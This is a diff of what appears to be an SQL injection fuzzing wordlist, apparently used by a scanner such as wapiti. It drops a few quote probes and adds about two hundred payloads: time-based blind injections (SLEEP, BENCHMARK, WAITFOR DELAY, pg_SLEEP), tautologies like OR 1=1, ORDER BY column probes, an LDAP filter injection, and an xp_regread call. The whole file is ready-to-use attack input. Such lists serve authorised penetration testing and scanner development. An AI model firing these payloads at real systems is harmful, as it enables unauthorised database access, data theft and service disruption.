@@ -1,9 +1,6 @@
-'
 OR 1=1
 # from wapiti
 ORDER BY SLEEP(5)
-"
-''
 1 or sleep(__TIME__)#
 " or sleep(__TIME__)#
 benchmark(10000000,MD5(1))#
@@ -49,7 +46,6 @@ waitfor delay '0:0:20' --
 and 0=benchmark(3000000,MD5(1))%20--
 SLEEP(1) /*' or SLEEP(1) or '" or SLEEP(1) or "*/
 AND (SELECT * FROM (SELECT(SLEEP(5)))YjoC) AND '%'='
-`
 OR x=x
 ' waitfor delay '0:0:20' /*
 and 0=benchmark(3000000,MD5(1))%20%23
@@ -78,15 +74,12 @@ SLEEP(5)#
 " waitfor delay '0:0:20' --
 ' and 0=benchmark(3000000,MD5(1))%20%23
 ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6
-""
-')
 OR x=x#
 SLEEP(5)--
 ' or sleep(__TIME__)='
 ) waitfor delay '0:0:20' /*
 " and 0=benchmark(3000000,MD5(1))%20/*
 ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7
-")
 OR x=y#
 SLEEP(5)="
 ) waitfor delay '0:0:20' --
@@ -98,3 +91,210 @@ OR 1=1--
 SLEEP(5)='
 "hi"") or (""a""=""a"
 )) waitfor delay '0:0:20' /*
+" and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9
+';
+delete
+OR 1=0--
+or SLEEP(5)
+') or sleep(__TIME__)='
+)) waitfor delay '0:0:20' --
+) and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10
+";
+\\
+like
+OR x=x--
+or SLEEP(5)#
+))) waitfor delay '0:0:20' /*
+) and 0=benchmark(3000000,MD5(1))%20--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11
+%'
+OR x=y--
+or SLEEP(5)--
+))) waitfor delay '0:0:20' --
+) and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12
+%"
+' or "
+or SLEEP(5)="
+')) or sleep(__TIME__)='
+)))) waitfor delay '0:0:20' /*
+OR 3409=3409 AND ('pytW' LIKE 'pytW
+)) and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13
+%')
+-- or #
+or SLEEP(5)='
+*(|(objectclass=*))
+)))) waitfor delay '0:0:20' --
+OR 3409=3409 AND ('pytW' LIKE 'pytY
+)) and 0=benchmark(3000000,MD5(1))%20--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14
+%")
+' OR '1
+HAVING 1=1
+waitfor delay '00:00:05'
+))))) waitfor delay '0:0:20' --
+)) and 0=benchmark(3000000,MD5(1))%20%23
+declare @q nvarchar (200) 0x730065006c00650063 ...
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15
+or 0=0 #
+HAVING 1=0
+' OR 1 -- -
+waitfor delay '00:00:05'--
+';waitfor delay '0:0:__TIME__'--
+)))))) waitfor delay '0:0:20' --
+))) and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16
+insert
+" OR "" = "
+HAVING 1=1#
+waitfor delay '00:00:05'#
+') waitfor delay '0:0:20' /*
+))) and 0=benchmark(3000000,MD5(1))%20--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17
+")))
+HAVING 1=0#
+" OR 1 = 1 -- -
+benchmark(50000000,MD5(1))
+') waitfor delay '0:0:20' --
+');waitfor delay '0:0:__TIME__'--
+))) and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18
+' OR '' = '
+) or ('a'='a
+HAVING 1=1--
+") waitfor delay '0:0:20' /*
+benchmark(50000000,MD5(1))--
+)))) and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19
+'='
+HAVING 1=0--
+; exec xp_regread
+benchmark(50000000,MD5(1))#
+") waitfor delay '0:0:20' --
+)))) and 0=benchmark(3000000,MD5(1))%20--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20
+*|
+'LIKE'
+AND 1=1
+')) waitfor delay '0:0:20' /*
+or benchmark(50000000,MD5(1))
+'));waitfor delay '0:0:__TIME__'--
+)))) and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21
+'=0--+
+AND 1=0
+')) waitfor delay '0:0:20' --
+or benchmark(50000000,MD5(1))--
+') and 0=benchmark(3000000,MD5(1))%20/*
+@var select @var as var into temp end --
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22
+AND 1=1--
+")) waitfor delay '0:0:20' /*
+or benchmark(50000000,MD5(1))#
+') and 0=benchmark(3000000,MD5(1))%20--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23
+asc
+AND 1=0--
+' OR 'x'='x
+pg_SLEEP(5)
+")) waitfor delay '0:0:20' --
+') and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24
+(||6)
+AND 1=1#
+pg_SLEEP(5)--
+' AND id IS NULL; --
+'))) waitfor delay '0:0:20' /*
+") and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25
+AND 1=0#
+pg_SLEEP(5)#
+"a"" or 3=3--"
+'''''''''''''UNION SELECT '2
+'))) waitfor delay '0:0:20' --
+' or benchmark(10000000,MD5(1))#
+") and 0=benchmark(3000000,MD5(1))%20--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26
+%00
+or pg_SLEEP(5)
+AND 1=1 AND '%'='
+"))) waitfor delay '0:0:20' /*
+") and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27
+/*…*/
+or pg_SLEEP(5)--
+AND 1=0 AND '%'='
+"))) waitfor delay '0:0:20' --
+')) and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28
+or 0=0 --
+or pg_SLEEP(5)#
+AND 1083=1083 AND (1427=1427
+')))) waitfor delay '0:0:20' /*
+') or benchmark(10000000,MD5(1))#
+')) and 0=benchmark(3000000,MD5(1))%20--
++		addition, concatenate (or space in url)
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29
+'\"
+1 waitfor delay '0:0:10'--
+AND 7506=9091 AND (5913=5913
+||		(double pipe) concatenate
+')))) waitfor delay '0:0:20' --
+')) and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30
+or 'a'='a
+AnD SLEEP(5)
+AND 1083=1083 AND ('1427=1427
+")))) waitfor delay '0:0:20' /*
+%		wildcard attribute indicator
+")) and 0=benchmark(3000000,MD5(1))%20/*
+hi or 1=1 --"
+AnD SLEEP(5)--
+ORDER BY 1,SLEEP(5)#
+@variable	local variable
+AND 7506=9091 AND ('5913=5913
+")))) waitfor delay '0:0:20' --
+')) or benchmark(10000000,MD5(1))#
+")) and 0=benchmark(3000000,MD5(1))%20--
+or a = a
+AnD SLEEP(5)#
+ORDER BY 1,SLEEP(5),3#
+@@variable	global variable
+AND 7300=7300 AND 'pKlZ'='pKlZ
+'))))) waitfor delay '0:0:20' /*
+")) and 0=benchmark(3000000,MD5(1))%20%23
+# Numeric
+&&SLEEP(5)
+UNION ALL SELECT
+ORDER BY 1,SLEEP(5),3,4#
+AND 7300=7300 AND 'pKlZ'='pKlY
+'))))) waitfor delay '0:0:20' --
+'))) and 0=benchmark(3000000,MD5(1))%20/*
+AND 1
+&&SLEEP(5)--
+) or sleep(__TIME__)='
+AND 7300=7300 AND ('pKlZ'='pKlZ
+"))))) waitfor delay '0:0:20' /*
+'))) and 0=benchmark(3000000,MD5(1))%20--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5#
+AND 0
+&&SLEEP(5)#
+' or pg_sleep(__TIME__)--
+AND 7300=7300 AND ('pKlZ'='pKlY
+"))))) waitfor delay '0:0:20' --
+)) or benchmark(10000000,MD5(1))#
+'))) and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6#
+AND true
+hi' or 'a'='a
+' AnD SLEEP(5) ANd '1
+AS INJECTX WHERE 1=1 AND 1=1
+')))))) waitfor delay '0:0:20' /*
+"))) and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7#
+0
+AND false
+'&&SLEEP(5)&&'1
